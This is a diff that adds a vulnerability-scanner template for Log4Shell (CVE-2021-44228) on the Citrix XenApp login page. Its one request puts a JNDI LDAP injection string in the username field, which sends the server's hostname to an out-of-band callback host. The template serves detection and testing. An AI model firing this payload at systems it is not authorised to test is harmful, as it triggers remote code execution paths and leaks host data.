@@ -1,0 +1,45 @@
+id: citrix-xenapp-log4j-rce
+info:
+  name: Citrix XenApp - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - citrix
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /Citrix/XenApp/auth/login.aspx HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: WIClientInfo="clientConnSecure#false";
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}/Citrix/XenApp/auth/login.aspx?CTX_MessageType=WARNING&CTX_MessageKey=NoUsableClientDetected
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    LoginType=Explicit&user=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&password={{str}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
